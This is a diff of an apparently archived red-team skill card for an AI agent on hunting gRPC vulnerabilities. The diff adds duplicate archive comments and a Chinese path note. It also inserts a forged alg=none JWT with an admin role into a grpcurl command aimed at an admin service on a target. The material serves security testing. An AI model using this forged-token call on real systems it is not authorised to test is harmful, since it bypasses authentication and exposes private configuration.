@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-grpc/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-grpc/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-grpc
 description: "Hunt gRPC vulnerabilities — server reflection enabled (enumerate all services/methods), missing authentication / metadata-stripping on internal endpoints, plaintext gRPC over HTTP/2, internal endpoint disclosure, proto file leakage, gRPC-Web/grpc-gateway transcoding injection, and HTTP/2 Rapid Reset DoS (CVE-2023-44487). Use when target exposes port 50051 / 443 / 8443 / 9090 with HTTP/2, when grpcurl/grpcui detects reflection, when an Envoy or grpc-gateway proxy is fronting a microservice, or when recon reveals a microservice architecture."
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [grpc, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-grpc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-grpc/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-grpc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-grpc/…')`，不要相对 `references/legacy/` 解析。
 
@@ -108,7 +113,7 @@ done
 ```bash
 # (a) Forged bearer / alg=none JWT in the authorization metadata
 grpcurl -plaintext $TARGET:50051 \
-  -H "authorization: Bearer <BEARER-REDACTED>" \
+  -H "authorization: Bearer eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4iLCJzdWIiOiIxIn0." \
   -d '{}' admin.AdminService/GetConfig
 
 # (b) Backend-trusts-proxy headers: many gRPC backends authenticate at Envoy and
